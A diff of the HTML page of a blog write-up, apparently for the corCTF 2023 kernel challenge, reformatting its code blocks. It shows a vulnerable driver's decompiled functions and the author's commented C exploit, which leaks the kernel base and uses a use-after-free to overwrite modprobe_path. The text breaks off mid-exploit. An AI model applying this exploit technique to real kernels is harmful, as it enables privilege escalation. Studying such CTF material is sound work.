@@ -5,27 +5,27 @@
         <meta name="viewport" content="width=device-width, initial-scale=1">
         <meta name="robots" content="noodp" />
         <title>corCTF 2023 - Chovid99&#39;s Blog</title><meta name="Description" content="Security&#39;s blog made by Chovid99">
-  <meta name="twitter:card" content="summary_large_image">
-  <meta name="twitter:image" content="https://chovid99.github.io/C99-web-card.png">
-  <meta name="twitter:title" content="corCTF 2023">
-  <meta name="twitter:description" content="Writeup for corCTF 2023">
-      <meta name="twitter:site" content="@Chovid99">
+	<meta name="twitter:card" content="summary_large_image">
+	<meta name="twitter:image" content="https://chovid99.github.io/C99-web-card.png">
+	<meta name="twitter:title" content="corCTF 2023">
+	<meta name="twitter:description" content="Writeup for corCTF 2023">
+			<meta name="twitter:site" content="@Chovid99">
 <meta property="og:url" content="https://chovid99.github.io/posts/corctf-2023/">
-  <meta property="og:site_name" content="Chovid99&#39;s Blog">
-  <meta property="og:title" content="corCTF 2023">
-  <meta property="og:description" content="Writeup for corCTF 2023">
-  <meta property="og:locale" content="en">
-  <meta property="og:type" content="article">
-    <meta property="article:section" content="posts">
-    <meta property="article:published_time" content="2023-06-12T09:00:01+07:00">
-    <meta property="article:modified_time" content="2023-07-31T09:30:18+07:00">
-    <meta property="article:tag" content="Writeup">
-    <meta property="article:tag" content="CorCTF">
-    <meta property="article:tag" content="Pwn">
-    <meta property="article:tag" content="Kernel">
-    <meta property="article:tag" content="Uaf">
-    <meta property="article:tag" content="2023">
-    <meta property="og:image" content="https://chovid99.github.io/C99-web-card.png">
+	<meta property="og:site_name" content="Chovid99&#39;s Blog">
+	<meta property="og:title" content="corCTF 2023">
+	<meta property="og:description" content="Writeup for corCTF 2023">
+	<meta property="og:locale" content="en">
+	<meta property="og:type" content="article">
+		<meta property="article:section" content="posts">
+		<meta property="article:published_time" content="2023-06-12T09:00:01+07:00">
+		<meta property="article:modified_time" content="2023-07-31T09:30:18+07:00">
+		<meta property="article:tag" content="Writeup">
+		<meta property="article:tag" content="CorCTF">
+		<meta property="article:tag" content="Pwn">
+		<meta property="article:tag" content="Kernel">
+		<meta property="article:tag" content="Uaf">
+		<meta property="article:tag" content="2023">
+		<meta property="og:image" content="https://chovid99.github.io/C99-web-card.png">
 <meta name="application-name" content="Chovid99&#39;s Blog">
 <meta name="apple-mobile-web-app-title" content="Chovid99&#39;s Blog"><meta name="theme-color" content="#ffffff"><meta name="msapplication-TileColor" content="#da532c"><link rel="shortcut icon" type="image/x-icon" href="/favicon.ico" />
         <link rel="icon" type="image/png" sizes="32x32" href="/favicon-32x32.png">
@@ -201,12 +201,12 @@
 <pre tabindex="0" class="chroma"><code class="language-c" data-lang="c"><span class="line"><span class="cl"><span class="kr">__int64</span> <span class="kr">__fastcall</span> <span class="nf">device_ioctl</span><span class="p">(</span><span class="kr">__int64</span> <span class="n">a1</span><span class="p">,</span> <span class="kt">int</span> <span class="n">a2</span><span class="p">,</span> <span class="kr">__int64</span> <span class="n">buf</span><span class="p">)</span>
 </span></span><span class="line"><span class="cl"><span class="p">{</span>
 </span></span><span class="line"><span class="cl">  <span class="kr">__int64</span> <span class="n">v4</span><span class="p">;</span> <span class="c1">// rax
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="kt">char</span> <span class="o">*</span><span class="n">v5</span><span class="p">;</span> <span class="c1">// rbx
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="kt">int</span> <span class="n">v6</span><span class="p">;</span> <span class="c1">// r13d
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="kr">__int64</span> <span class="n">v7</span><span class="p">;</span> <span class="c1">// rsi
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="kr">__int64</span> <span class="n">v8</span><span class="p">;</span> <span class="c1">// r12
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="kr">__int64</span> <span class="n">v9</span><span class="p">;</span> <span class="c1">// rax
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>
+</span></span></span><span class="line"><span class="cl">  <span class="kt">char</span> <span class="o">*</span><span class="n">v5</span><span class="p">;</span> <span class="c1">// rbx
+</span></span></span><span class="line"><span class="cl">  <span class="kt">int</span> <span class="n">v6</span><span class="p">;</span> <span class="c1">// r13d
+</span></span></span><span class="line"><span class="cl">  <span class="kr">__int64</span> <span class="n">v7</span><span class="p">;</span> <span class="c1">// rsi
+</span></span></span><span class="line"><span class="cl">  <span class="kr">__int64</span> <span class="n">v8</span><span class="p">;</span> <span class="c1">// r12
+</span></span></span><span class="line"><span class="cl">  <span class="kr">__int64</span> <span class="n">v9</span><span class="p">;</span> <span class="c1">// rax
+</span></span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">  <span class="k">if</span> <span class="p">(</span> <span class="n">a2</span> <span class="o">!=</span> <span class="mh">0xEDBEEF00</span> <span class="p">)</span>
 </span></span><span class="line"><span class="cl">    <span class="k">return</span> <span class="o">-</span><span class="mi">22LL</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">  <span class="n">v4</span> <span class="o">=</span> <span class="nf">kmalloc_trace</span><span class="p">(</span><span class="n">kmalloc_caches</span><span class="p">[</span><span class="mi">1</span><span class="p">],</span> <span class="mh">0x400DC0LL</span><span class="p">,</span> <span class="mh">0x60LL</span><span class="p">);</span>
@@ -289,12 +289,12 @@
 <pre tabindex="0" class="chroma"><code class="language-c" data-lang="c"><span class="line"><span class="cl"><span class="kr">__int64</span> <span class="kr">__fastcall</span> <span class="nf">cipher_write</span><span class="p">(</span><span class="kr">__int64</span> <span class="n">a1</span><span class="p">,</span> <span class="kr">__int64</span> <span class="n">buf</span><span class="p">,</span> <span class="kt">uint64_t</span> <span class="n">size</span><span class="p">)</span>
 </span></span><span class="line"><span class="cl"><span class="p">{</span>
 </span></span><span class="line"><span class="cl">  <span class="n">cipher_struct</span> <span class="o">*</span><span class="n">v3</span><span class="p">;</span> <span class="c1">// r15
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="kr">__int64</span> <span class="n">v5</span><span class="p">;</span> <span class="c1">// rax
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="kt">char</span> <span class="o">*</span><span class="n">v6</span><span class="p">;</span> <span class="c1">// rdi
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="kr">__int64</span> <span class="n">v7</span><span class="p">;</span> <span class="c1">// r13
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="kr">__int64</span> <span class="n">text_chunk</span><span class="p">;</span> <span class="c1">// rax
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="kr">__int64</span> <span class="n">v9</span><span class="p">;</span> <span class="c1">// rbx
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>
+</span></span></span><span class="line"><span class="cl">  <span class="kr">__int64</span> <span class="n">v5</span><span class="p">;</span> <span class="c1">// rax
+</span></span></span><span class="line"><span class="cl">  <span class="kt">char</span> <span class="o">*</span><span class="n">v6</span><span class="p">;</span> <span class="c1">// rdi
+</span></span></span><span class="line"><span class="cl">  <span class="kr">__int64</span> <span class="n">v7</span><span class="p">;</span> <span class="c1">// r13
+</span></span></span><span class="line"><span class="cl">  <span class="kr">__int64</span> <span class="n">text_chunk</span><span class="p">;</span> <span class="c1">// rax
+</span></span></span><span class="line"><span class="cl">  <span class="kr">__int64</span> <span class="n">v9</span><span class="p">;</span> <span class="c1">// rbx
+</span></span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">  <span class="n">v3</span> <span class="o">=</span> <span class="o">*</span><span class="p">(</span><span class="n">cipher_struct</span> <span class="o">**</span><span class="p">)(</span><span class="n">a1</span> <span class="o">+</span> <span class="mh">0xC0</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">  <span class="k">if</span> <span class="p">(</span> <span class="n">size</span> <span class="o">&gt;</span> <span class="mh">0x1000</span> <span class="p">)</span>
 </span></span><span class="line"><span class="cl">    <span class="k">return</span> <span class="o">-</span><span class="mi">12LL</span><span class="p">;</span>
@@ -390,10 +390,10 @@
 <pre tabindex="0" class="chroma"><code class="language-c" data-lang="c"><span class="line"><span class="cl"><span class="kr">__int64</span> <span class="kr">__fastcall</span> <span class="nf">cipher_read</span><span class="p">(</span><span class="kr">__int64</span> <span class="n">a1</span><span class="p">,</span> <span class="kr">__int64</span> <span class="n">buf</span><span class="p">,</span> <span class="kt">uint64_t</span> <span class="n">size</span><span class="p">)</span>
 </span></span><span class="line"><span class="cl"><span class="p">{</span>
 </span></span><span class="line"><span class="cl">  <span class="n">cipher_struct</span> <span class="o">*</span><span class="n">v3</span><span class="p">;</span> <span class="c1">// r15
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="kr">__int64</span> <span class="n">v5</span><span class="p">;</span> <span class="c1">// rax
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="kr">__int64</span> <span class="n">v6</span><span class="p">;</span> <span class="c1">// r12
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="kr">__int64</span> <span class="n">v7</span><span class="p">;</span> <span class="c1">// rbx
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>
+</span></span></span><span class="line"><span class="cl">  <span class="kr">__int64</span> <span class="n">v5</span><span class="p">;</span> <span class="c1">// rax
+</span></span></span><span class="line"><span class="cl">  <span class="kr">__int64</span> <span class="n">v6</span><span class="p">;</span> <span class="c1">// r12
+</span></span></span><span class="line"><span class="cl">  <span class="kr">__int64</span> <span class="n">v7</span><span class="p">;</span> <span class="c1">// rbx
+</span></span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">  <span class="n">v3</span> <span class="o">=</span> <span class="o">*</span><span class="p">(</span><span class="n">cipher_struct</span> <span class="o">**</span><span class="p">)(</span><span class="n">a1</span> <span class="o">+</span> <span class="mh">0xC0</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">  <span class="n">v5</span> <span class="o">=</span> <span class="nf">raw_spin_lock_irqsave</span><span class="p">(</span><span class="o">&amp;</span><span class="n">v3</span><span class="o">-&gt;</span><span class="n">spinlock</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">  <span class="n">v6</span> <span class="o">=</span> <span class="n">v5</span><span class="p">;</span>
@@ -644,9 +644,9 @@
 </span></span></span><span class="line"><span class="cl"><span class="cp">#include</span> <span class="cpf">&lt;poll.h&gt;</span><span class="cp">
 </span></span></span><span class="line"><span class="cl"><span class="cp">#include</span> <span class="cpf">&lt;time.h&gt;</span><span class="cp">
 </span></span></span><span class="line"><span class="cl"><span class="cp">#include</span> <span class="cpf">&lt;unistd.h&gt;</span><span class="cp">
-</span></span></span><span class="line"><span class="cl"><span class="cp"></span>
+</span></span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="cp">#define modprobe_path kbase + 0x8a83a0
-</span></span></span><span class="line"><span class="cl"><span class="cp"></span><span class="kt">unsigned</span> <span class="kt">long</span> <span class="n">kbase</span><span class="p">;</span>
+</span></span></span><span class="line"><span class="cl"><span class="kt">unsigned</span> <span class="kt">long</span> <span class="n">kbase</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="kt">void</span> <span class="nf">fatal</span><span class="p">(</span><span class="k">const</span> <span class="kt">char</span> <span class="o">*</span><span class="n">msg</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">  <span class="nf">perror</span><span class="p">(</span><span class="n">msg</span><span class="p">);</span>
@@ -654,9 +654,9 @@
 </span></span><span class="line"><span class="cl"><span class="p">}</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="c1">// Helper method during debugging
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="kt">void</span> <span class="nf">print_data</span><span class="p">(</span><span class="kt">char</span> <span class="o">*</span><span class="n">buf</span><span class="p">,</span> <span class="kt">size_t</span> <span class="n">len</span><span class="p">)</span> <span class="p">{</span>
+</span></span></span><span class="line"><span class="cl"><span class="kt">void</span> <span class="nf">print_data</span><span class="p">(</span><span class="kt">char</span> <span class="o">*</span><span class="n">buf</span><span class="p">,</span> <span class="kt">size_t</span> <span class="n">len</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">  <span class="c1">// Try to print data
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="k">for</span> <span class="p">(</span><span class="kt">int</span> <span class="n">i</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span> <span class="n">i</span> <span class="o">&lt;</span> <span class="n">len</span><span class="p">;</span> <span class="n">i</span> <span class="o">+=</span> <span class="mi">8</span><span class="p">)</span> <span class="p">{</span>
+</span></span></span><span class="line"><span class="cl">  <span class="k">for</span> <span class="p">(</span><span class="kt">int</span> <span class="n">i</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span> <span class="n">i</span> <span class="o">&lt;</span> <span class="n">len</span><span class="p">;</span> <span class="n">i</span> <span class="o">+=</span> <span class="mi">8</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">    <span class="kt">char</span><span class="o">*</span> <span class="n">fmt_str</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">    <span class="k">if</span> <span class="p">((</span><span class="n">i</span> <span class="o">/</span> <span class="mi">8</span><span class="p">)</span> <span class="o">%</span> <span class="mi">2</span> <span class="o">==</span> <span class="mi">0</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">      <span class="n">fmt_str</span> <span class="o">=</span> <span class="s">&#34;0x%04x: 0x%016lx&#34;</span><span class="p">;</span>
@@ -690,7 +690,7 @@
 </span></span><span class="line"><span class="cl">  <span class="k">if</span> <span class="p">(</span><span class="n">fd</span> <span class="o">==</span> <span class="o">-</span><span class="mi">1</span><span class="p">)</span> <span class="nf">fatal</span><span class="p">(</span><span class="s">&#34;open(</span><span class="se">\&#34;</span><span class="s">/dev/kcipher</span><span class="se">\&#34;</span><span class="s">)&#34;</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">  <span class="c1">// Spray seq_operations
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="kt">int</span> <span class="n">spray</span><span class="p">[</span><span class="mi">50</span><span class="p">];</span>
+</span></span></span><span class="line"><span class="cl">  <span class="kt">int</span> <span class="n">spray</span><span class="p">[</span><span class="mi">50</span><span class="p">];</span>
 </span></span><span class="line"><span class="cl">  <span class="k">for</span> <span class="p">(</span><span class="kt">int</span> <span class="n">i</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span> <span class="n">i</span> <span class="o">&lt;</span> <span class="mi">50</span><span class="p">;</span> <span class="n">i</span><span class="o">++</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">    <span class="n">spray</span><span class="p">[</span><span class="n">i</span><span class="p">]</span> <span class="o">=</span> <span class="nf">open</span><span class="p">(</span><span class="s">&#34;/proc/self/stat&#34;</span><span class="p">,</span> <span class="n">O_RDONLY</span> <span class="o">|</span> <span class="n">O_NOCTTY</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    <span class="k">if</span> <span class="p">(</span><span class="n">spray</span><span class="p">[</span><span class="n">i</span><span class="p">]</span> <span class="o">==</span> <span class="o">-</span><span class="mi">1</span><span class="p">)</span>
@@ -704,21 +704,21 @@
 </span></span></span><span class="line"><span class="cl"><span class="cm">    Get Leak
 </span></span></span><span class="line"><span class="cl"><span class="cm">  */</span>
 </span></span><span class="line"><span class="cl">  <span class="c1">// Initialize kcipher inode device
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="kt">unsigned</span> <span class="kt">long</span> <span class="n">cipher_key</span> <span class="o">=</span> <span class="mh">0x30</span><span class="p">;</span>
+</span></span></span><span class="line"><span class="cl">  <span class="kt">unsigned</span> <span class="kt">long</span> <span class="n">cipher_key</span> <span class="o">=</span> <span class="mh">0x30</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">  <span class="kt">unsigned</span> <span class="kt">long</span> <span class="n">cipher_mode</span> <span class="o">=</span> <span class="p">(</span><span class="n">cipher_key</span> <span class="o">&lt;&lt;</span> <span class="mi">32</span><span class="p">)</span> <span class="o">+</span> <span class="mh">0x0</span><span class="p">;</span> <span class="c1">// Set cipher_key to 0x30, cipher_mode to 0 (rot). Why do we need to rot it? It will be explained later.
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="kt">int</span> <span class="n">cipher_fd</span> <span class="o">=</span> <span class="nf">ioctl</span><span class="p">(</span><span class="n">fd</span><span class="p">,</span> <span class="mh">0xedbeef00</span><span class="p">,</span> <span class="o">&amp;</span><span class="n">cipher_mode</span><span class="p">);</span>
+</span></span></span><span class="line"><span class="cl">  <span class="kt">int</span> <span class="n">cipher_fd</span> <span class="o">=</span> <span class="nf">ioctl</span><span class="p">(</span><span class="n">fd</span><span class="p">,</span> <span class="mh">0xedbeef00</span><span class="p">,</span> <span class="o">&amp;</span><span class="n">cipher_mode</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">  <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;[+] cipher_fd = %d</span><span class="se">\n</span><span class="s">&#34;</span><span class="p">,</span> <span class="n">cipher_fd</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">  <span class="c1">// First bug: 
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// Calling kmalloc doesn&#39;t clear its content. We call write(cipher_fd, buf, 0x20) to trigger kmalloc(0x20).
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// Then, because the cipher_write used strncpy, the allocated chunk&#39;s content won&#39;t be overwritten with our buf,
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// because buf is empty.
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// So, after this write() call, the cipher_fd-&gt;priv-&gt;text will contains seq_operations struct leftover. 
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="kt">char</span> <span class="n">buf</span><span class="p">[</span><span class="mh">0x20</span><span class="p">]</span> <span class="o">=</span> <span class="p">{</span><span class="mi">0</span><span class="p">};</span>
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// Calling kmalloc doesn&#39;t clear its content. We call write(cipher_fd, buf, 0x20) to trigger kmalloc(0x20).
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// Then, because the cipher_write used strncpy, the allocated chunk&#39;s content won&#39;t be overwritten with our buf,
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// because buf is empty.
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// So, after this write() call, the cipher_fd-&gt;priv-&gt;text will contains seq_operations struct leftover. 
+</span></span></span><span class="line"><span class="cl">  <span class="kt">char</span> <span class="n">buf</span><span class="p">[</span><span class="mh">0x20</span><span class="p">]</span> <span class="o">=</span> <span class="p">{</span><span class="mi">0</span><span class="p">};</span>
 </span></span><span class="line"><span class="cl">  <span class="nf">write</span><span class="p">(</span><span class="n">cipher_fd</span><span class="p">,</span> <span class="n">buf</span><span class="p">,</span> <span class="k">sizeof</span><span class="p">(</span><span class="n">buf</span><span class="p">));</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">  <span class="c1">// Call read(), and the cipher_fd-&gt;priv-&gt;text contents will be encrypted via rot(0x30). So, we need to subtract it first
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="nf">read</span><span class="p">(</span><span class="n">cipher_fd</span><span class="p">,</span> <span class="n">buf</span><span class="p">,</span> <span class="k">sizeof</span><span class="p">(</span><span class="n">buf</span><span class="p">));</span>
+</span></span></span><span class="line"><span class="cl">  <span class="nf">read</span><span class="p">(</span><span class="n">cipher_fd</span><span class="p">,</span> <span class="n">buf</span><span class="p">,</span> <span class="k">sizeof</span><span class="p">(</span><span class="n">buf</span><span class="p">));</span>
 </span></span><span class="line"><span class="cl">  <span class="nf">decrypt_helper</span><span class="p">(</span><span class="n">buf</span><span class="p">,</span> <span class="k">sizeof</span><span class="p">(</span><span class="n">buf</span><span class="p">),</span> <span class="n">cipher_key</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">  <span class="nf">print_data</span><span class="p">(</span><span class="n">buf</span><span class="p">,</span> <span class="k">sizeof</span><span class="p">(</span><span class="n">buf</span><span class="p">));</span>
 </span></span><span class="line"><span class="cl">  <span class="n">kbase</span> <span class="o">=</span> <span class="o">*</span><span class="p">((</span><span class="kt">unsigned</span> <span class="kt">long</span> <span class="o">*</span><span class="p">)</span> <span class="p">(</span><span class="n">buf</span><span class="p">)</span> <span class="o">+</span> <span class="mi">1</span><span class="p">)</span> <span class="o">-</span> <span class="mh">0x15b870</span><span class="p">;</span>
@@ -729,26 +729,26 @@
 </span></span></span><span class="line"><span class="cl"><span class="cm">    Overwrite modprobe_path
 </span></span></span><span class="line"><span class="cl"><span class="cm">  */</span>
 </span></span><span class="line"><span class="cl">  <span class="c1">// There is a UAF bug during creating the inode device. Assigning cipher_mode larger than 4 will free the cipher_fd_2-&gt;priv,
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// but the inode will remain active due to the bug in device_ioctl. So, cipher_fd_2-&gt;priv is a freed chunk (UAF).
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="n">cipher_mode</span> <span class="o">=</span> <span class="mh">0x000000005</span><span class="p">;</span>
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// but the inode will remain active due to the bug in device_ioctl. So, cipher_fd_2-&gt;priv is a freed chunk (UAF).
+</span></span></span><span class="line"><span class="cl">  <span class="n">cipher_mode</span> <span class="o">=</span> <span class="mh">0x000000005</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">  <span class="nf">ioctl</span><span class="p">(</span><span class="n">fd</span><span class="p">,</span> <span class="mh">0xedbeef00</span><span class="p">,</span> <span class="o">&amp;</span><span class="n">cipher_mode</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">  <span class="kt">int</span> <span class="n">cipher_fd_2</span> <span class="o">=</span> <span class="mi">5</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">  <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;[+] cipher_fd_2 = %d</span><span class="se">\n</span><span class="s">&#34;</span><span class="p">,</span> <span class="n">cipher_fd_2</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">  <span class="c1">// With the write, create a decrypted fake_priv with size 0x60, so that when the write trigger kmalloc(0x60),
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// it will reside in the previous freed priv (cipher_fd_2-&gt;priv).
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// After the write() call, technically we now have overlapping chunk, where cipher_fd-&gt;priv-&gt;text  == cipher_fd_2-&gt;priv. 
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">//
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// Now, the plan is we want to make the cipher_fd_2-&gt;priv-&gt;text text pointed to the modprobe_path, then overwrite it with read().
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// To do that, we can simply interact with the write(cipher_fd) to create a fake priv.
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// Now, this is the reason why we set cipher_fd-&gt;priv-&gt;cipher_mode to rot and key to 0x30. The fake priv contains a lot of null bytes,
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// which won&#39;t work because the write() use strncpy. So, we&#39;re going to decrypt the original payload first, so that it won&#39;t contain null bytes.
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// Then, we encrypt it with read(cipher_fd), so that the fake_priv back to the original payload that we want (And with this, we can write null bytes).
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">//
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// We&#39;re going to overwrite the first 5 bytes of modprobe_path from &#34;/sbin&#34; to &#34;/tmp/&#34;.
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// To do that, we&#39;re going to modify the fake_priv 5 times, by using xor with the correct key, so that the content of fake_priv-&gt;text (which is modprobe_path),
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// will be changed to our chosen string via xor.
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="kt">char</span> <span class="o">*</span><span class="n">src</span> <span class="o">=</span> <span class="s">&#34;/sbin&#34;</span><span class="p">;</span>
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// it will reside in the previous freed priv (cipher_fd_2-&gt;priv).
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// After the write() call, technically we now have overlapping chunk, where cipher_fd-&gt;priv-&gt;text  == cipher_fd_2-&gt;priv. 
+</span></span></span><span class="line"><span class="cl">  <span class="c1">//
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// Now, the plan is we want to make the cipher_fd_2-&gt;priv-&gt;text text pointed to the modprobe_path, then overwrite it with read().
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// To do that, we can simply interact with the write(cipher_fd) to create a fake priv.
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// Now, this is the reason why we set cipher_fd-&gt;priv-&gt;cipher_mode to rot and key to 0x30. The fake priv contains a lot of null bytes,
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// which won&#39;t work because the write() use strncpy. So, we&#39;re going to decrypt the original payload first, so that it won&#39;t contain null bytes.
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// Then, we encrypt it with read(cipher_fd), so that the fake_priv back to the original payload that we want (And with this, we can write null bytes).
+</span></span></span><span class="line"><span class="cl">  <span class="c1">//
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// We&#39;re going to overwrite the first 5 bytes of modprobe_path from &#34;/sbin&#34; to &#34;/tmp/&#34;.
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// To do that, we&#39;re going to modify the fake_priv 5 times, by using xor with the correct key, so that the content of fake_priv-&gt;text (which is modprobe_path),
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// will be changed to our chosen string via xor.
+</span></span></span><span class="line"><span class="cl">  <span class="kt">char</span> <span class="o">*</span><span class="n">src</span> <span class="o">=</span> <span class="s">&#34;/sbin&#34;</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">  <span class="kt">char</span> <span class="o">*</span><span class="n">target</span> <span class="o">=</span> <span class="s">&#34;/tmp/&#34;</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">  <span class="kt">unsigned</span> <span class="kt">long</span> <span class="n">prev_key</span> <span class="o">=</span> <span class="mh">0x0</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">  <span class="k">for</span> <span class="p">(</span><span class="kt">int</span> <span class="n">i</span><span class="o">=</span><span class="mi">5</span><span class="p">;</span> <span class="n">i</span> <span class="o">&gt;=</span> <span class="mi">1</span><span class="p">;</span> <span class="n">i</span><span class="o">--</span><span class="p">)</span> <span class="p">{</span>
@@ -761,21 +761,21 @@
 </span></span><span class="line"><span class="cl">    <span class="o">*</span><span class="p">(</span><span class="kt">unsigned</span> <span class="kt">long</span> <span class="o">*</span><span class="p">)(</span><span class="n">fake_priv_data</span> <span class="o">+</span> <span class="mh">0x10</span><span class="p">)</span> <span class="o">=</span> <span class="p">(</span><span class="n">modprobe_path</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// We need to do this because the write is using strncpy, which doesn&#39;t allow us to write null byte. So, we
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="c1">// try to decrypt it first with rot, so that when it got encrypted, it goes back to our original payload.
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="nf">decrypt_helper</span><span class="p">(</span><span class="n">fake_priv_data</span><span class="p">,</span> <span class="k">sizeof</span><span class="p">(</span><span class="n">fake_priv_data</span><span class="p">),</span> <span class="n">cipher_key</span><span class="p">);</span>
+</span></span></span><span class="line"><span class="cl">    <span class="c1">// try to decrypt it first with rot, so that when it got encrypted, it goes back to our original payload.
+</span></span></span><span class="line"><span class="cl">    <span class="nf">decrypt_helper</span><span class="p">(</span><span class="n">fake_priv_data</span><span class="p">,</span> <span class="k">sizeof</span><span class="p">(</span><span class="n">fake_priv_data</span><span class="p">),</span> <span class="n">cipher_key</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    <span class="nf">write</span><span class="p">(</span><span class="n">cipher_fd</span><span class="p">,</span> <span class="n">fake_priv_data</span><span class="p">,</span> <span class="k">sizeof</span><span class="p">(</span><span class="n">fake_priv_data</span><span class="p">));</span>
 </span></span><span class="line"><span class="cl">    <span class="nf">read</span><span class="p">(</span><span class="n">cipher_fd</span><span class="p">,</span> <span class="n">fake_priv_data</span><span class="p">,</span> <span class="k">sizeof</span><span class="p">(</span><span class="n">fake_priv_data</span><span class="p">));</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// Now that the fake private_data is ready, call read() to the cipher_fd_2.
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="c1">// When we call read() to the cipher_fd_2, the text chunk is now pointed to the modprobe_path (because the priv == chipher_fd-&gt;priv-&gt;text)
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="nf">read</span><span class="p">(</span><span class="n">cipher_fd_2</span><span class="p">,</span> <span class="n">buf</span><span class="p">,</span> <span class="mh">0x60</span><span class="p">);</span>
